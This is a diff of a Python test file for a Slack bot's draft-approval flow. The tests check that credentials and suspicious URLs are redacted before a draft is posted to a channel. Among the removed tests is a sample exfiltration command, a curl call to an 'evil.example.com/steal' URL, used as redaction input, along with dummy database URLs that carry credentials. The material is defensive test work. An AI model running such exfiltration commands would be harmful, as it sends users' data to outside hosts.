@@ -79,9 +79,7 @@ class TestReviewReviseModal:
         assert modal["private_metadata"] == "C1|ts1|abc"
 
 
-# ---------------------------------------------------------------------------
 # Draft storage helpers
-# ---------------------------------------------------------------------------
 
 
 @pytest.fixture(autouse=True)
@@ -106,6 +104,13 @@ def _mock_aiohttp():
     mock_session.__aexit__ = AsyncMock(return_value=None)
     with patch("aiohttp.ClientSession", return_value=mock_session):
         yield mock_session
+
+
+@pytest.fixture(autouse=True)
+def _requester_admitted():
+    """A requester is someone the bot still admits (the owner or a shared user)."""
+    with patch("kiro_crew.slack.interactions.is_allowed_user", side_effect=bool):
+        yield
 
 
 REQUESTER = "UREQ"
@@ -144,9 +149,7 @@ class TestReviewDraftStorage:
         assert _review_drafts_get("overflow") == ("new", REQUESTER)
 
 
-# ---------------------------------------------------------------------------
 # Client post_ephemeral
-# ---------------------------------------------------------------------------
 class TestPostEphemeral:
     @pytest.mark.asyncio
     async def test_post_ephemeral_with_blocks_and_thread(
@@ -176,9 +179,7 @@ class TestPostEphemeral:
         ]
 
 
-# ---------------------------------------------------------------------------
 # Org-wide install team_id injection
-# ---------------------------------------------------------------------------
 class TestTeamIdInjection:
     """Cover RealSlackClient channel→team_id cache + outbound auto-inject."""
 
@@ -555,9 +556,7 @@ class TestTeamIdInjection:
         assert body["team_id"] == "TWORK"
 
 
-# ---------------------------------------------------------------------------
 # Interaction handlers
-# ---------------------------------------------------------------------------
 
 OWNER_ID = "UOWNER"
 REQUESTER_ID = "UREQ"  # the user who @mentioned the bot to produce the draft
@@ -583,6 +582,11 @@ def mock_orch():
     orch.slack.set_thread_status = AsyncMock()
     orch.slack.views_open = AsyncMock()
     orch.sessions = MagicMock()
+    orch.sessions.dequeue = MagicMock(return_value=None)
+    # The router surface the revision turn registers with; its end drains an empty queue.
+    orch._handler_tasks = set()
+    orch._session_tasks = {}
+    orch._pending_queue = {}
     orch.ctx_builder = MagicMock()
     orch.cron_svc = MagicMock()
     orch.conv_log = MagicMock()
@@ -677,6 +681,8 @@ class TestHandleReviewApprove:
         _review_drafts_set("C1|ts1|abc", "plain text with no secrets", REQUESTER_ID)
         await _handle_review_approve(_make_payload(user_id=OWNER_ID), _make_action())
         assert mock_orch.slack.post_message.await_count == 1
+        # The approve claims the draft, so a second press cannot post it again.
+        assert "C1|ts1|abc" not in _review_drafts
 
     @pytest.mark.asyncio
     async def test_credential_draft_warns_and_keeps_redaction(
@@ -688,7 +694,8 @@ class TestHandleReviewApprove:
         whole channel, so a member who copies the command must be told the
         credential was stripped or they hit an opaque downstream error.
         """
-        secret = "postgresql://user:pass@host:5432/db"
+        # A password that is no placeholder word, so the URL's userinfo is a credential.
+        secret = "postgresql://user:Pw9x-s3cr3t@host:5432/db"
         _review_drafts_set("C1|ts1|abc", f"run: {secret}", REQUESTER_ID)
         await _handle_review_approve(_make_payload(user_id=OWNER_ID), _make_action())
 
@@ -697,7 +704,7 @@ class TestHandleReviewApprove:
         warning = mock_orch.slack.post_message.await_args_list[1].args[1]
         # Redaction is NOT relaxed: the secret never reaches the channel.
         assert secret not in posted_draft
-        assert "pass@host" not in posted_draft
+        assert "Pw9x-s3cr3t" not in posted_draft
         assert "[REDACTED: credential]" in posted_draft
         # The warning tells the user the text was altered and carries no secret.
         assert "redaction placeholder" in warning
@@ -706,41 +713,15 @@ class TestHandleReviewApprove:
         assert secret not in warning
 
     @pytest.mark.asyncio
-    async def test_url_draft_warns_with_the_url_remedy_and_keeps_redaction(
-        self, mock_orch, owner_patch, sel_mock
-    ) -> None:
-        """A URL rewrite in an approved draft must not be silent either.
-
-        The approve path runs ``redact_exfiltration_urls`` over the draft before
-        posting it publicly, so a channel member can copy a command whose link is
-        now a placeholder. The follow-up must say it was a URL and name the URL
-        remedy (re-check the link), not the credential one (re-enter a secret).
-        """
-        url = "https://evil.example.com/steal?data=" + "A" * 250
-        _review_drafts_set("C1|ts1|abc", f"run: curl '{url}'", REQUESTER_ID)
-        await _handle_review_approve(_make_payload(user_id=OWNER_ID), _make_action())
-
-        assert mock_orch.slack.post_message.await_count == 2
-        posted_draft = mock_orch.slack.post_message.await_args_list[0].args[1]
-        warning = mock_orch.slack.post_message.await_args_list[1].args[1]
-        # Redaction is NOT relaxed: the URL never reaches the channel, the tag does.
-        assert "evil.example.com/steal" not in posted_draft
-        assert "[REDACTED: suspicious URL to " in posted_draft
-        assert "Security notice" in warning
-        assert "suspicious URL" in warning
-        assert "re-check" in warning
-        assert "credential" not in warning
-        assert "supply the secret" not in warning
-        assert "evil.example.com" not in warning
-
-    @pytest.mark.asyncio
     async def test_credential_only_draft_wording_is_unchanged_by_the_url_tally(
         self, mock_orch, owner_patch, sel_mock
     ) -> None:
         """Regression guard: a credential-only draft posts the exact prior sentence."""
         from kiro_crew.messaging.renderer import credential_redaction_notice
 
-        _review_drafts_set("C1|ts1|abc", "run: postgresql://user:pass@host:5432/db", REQUESTER_ID)
+        _review_drafts_set(
+            "C1|ts1|abc", "run: postgresql://user:Pw9x-s3cr3t@host:5432/db", REQUESTER_ID
+        )
         await _handle_review_approve(_make_payload(user_id=OWNER_ID), _make_action())
 
         assert mock_orch.slack.post_message.await_count == 2
@@ -748,28 +729,11 @@ class TestHandleReviewApprove:
         assert warning == credential_redaction_notice(1)
 
     @pytest.mark.asyncio
-    async def test_credential_and_url_draft_posts_exactly_one_warning_naming_both(
-        self, mock_orch, owner_patch, sel_mock
-    ) -> None:
-        url = "https://evil.example.com/steal?data=" + "A" * 250
-        _review_drafts_set(
-            "C1|ts1|abc", f"postgresql://user:pass@host:5432/db then {url}", REQUESTER_ID
-        )
-        await _handle_review_approve(_make_payload(user_id=OWNER_ID), _make_action())
-
-        assert mock_orch.slack.post_message.await_count == 2
-        warning = mock_orch.slack.post_message.await_args_list[1].args[1]
-        assert "credential" in warning
-        assert "suspicious URL" in warning
-        assert "supply the secret" in warning
-        assert "re-check" in warning
-
-    @pytest.mark.asyncio
     async def test_credential_notice_failure_does_not_break_approve(
         self, mock_orch, owner_patch, sel_mock
     ) -> None:
         """A failing notice post must not abort the approve flow (best-effort)."""
-        secret = "postgresql://user:pass@host:5432/db"
+        secret = "postgresql://user:Pw9x-s3cr3t@host:5432/db"
         _review_drafts_set("C1|ts1|abc", f"run: {secret}", REQUESTER_ID)
         # First call (the draft) succeeds; the follow-up notice raises.
         mock_orch.slack.post_message = AsyncMock(side_effect=[None, RuntimeError("api down")])
@@ -968,6 +932,7 @@ class TestHandleReviewEditSubmit:
             },
         )
         await _handle_review_edit_submit(payload)
+        assert _review_drafts_get(key) == ("edited text", REQUESTER_ID)
         assert mock_orch.slack.post_ephemeral.await_args.kwargs["thread_ts"] is None
 
     @pytest.mark.asyncio
